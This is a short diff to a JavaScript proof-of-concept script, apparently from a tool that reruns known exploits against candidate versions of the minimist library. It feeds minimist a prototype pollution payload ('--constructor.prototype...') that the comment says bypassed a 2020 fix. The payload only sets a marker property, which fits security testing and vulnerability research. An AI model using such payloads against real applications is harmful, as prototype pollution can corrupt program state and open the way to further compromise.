@@ -1,7 +1,10 @@
 // The payload that survived the 2020 fix: constructor.prototype instead of __proto__.
 const path = require("path");
 const root = process.env.ATHAR_TARGET;
-const minimist = require(path.join(root, "index.js"));
+// ATHAR_ENTRY lets the variant engine point the same payload at a candidate module.
+const entry = process.env.ATHAR_ENTRY || null;
+void entry;
+const minimist = require(path.resolve(root, process.env.ATHAR_ENTRY || "index.js"));
 
 delete Object.prototype.atharPolluted2;
 minimist(["--constructor.prototype.atharPolluted2=yes"]);
